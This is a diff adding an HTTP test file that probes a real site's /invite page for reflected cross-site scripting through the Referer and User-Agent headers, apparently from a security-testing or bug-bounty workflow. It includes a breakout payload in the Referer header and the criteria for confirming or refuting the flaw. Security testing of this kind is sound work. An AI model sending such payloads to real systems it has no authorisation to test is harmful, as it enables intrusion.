@@ -1,0 +1,25 @@
+# rxss-02 — request-HEADER reflection into the /invite HTML page
+# Covers the user's "any header" ask for THIS class: the only place a header could reach an
+# executing (text/html) context is the /invite page (app /v1/* responses are application/json).
+# NET-NEW: Referer/User-Agent never checked for reflection into an HTML surface (prior header work
+# = Host reset-poisoning [refuted, email reset disabled], Origin/CORS [refuted], CRLF [refuted]).
+# Operator fires via same-origin fetch from /invite, then reads the returned HTML text.
+
+# baseline
+GET /invite HTTP/1.1
+Host: clutch.instant-gaming.com
+Referer: https://clutch.instant-gaming.com/invite
+
+###
+
+# confirm (single changed variable: Referer carries the breakout marker; UA kept as a paired tell)
+GET /invite HTTP/1.1
+Host: clutch.instant-gaming.com
+Referer: https://clutch.instant-gaming.com/"><img src=x onerror=console.log('ig-rxss-REF-7391')>
+User-Agent: Mozilla/5.0 ig-rxss-UA-7391
+
+# ORACLE: inspect returned HTML.
+#   CONFIRM = either marker reflected UNENCODED into text/html (+ console.log fires on render).
+#   REFUTE  = neither header echoed, or echoed HTML-encoded, or not text/html.
+# NOTE: browser fetch may not let you set User-Agent; if so, Referer alone is the test.
+# STOP after one shot. If rxss-01 shows /invite is fully static, this is near-certain refute.
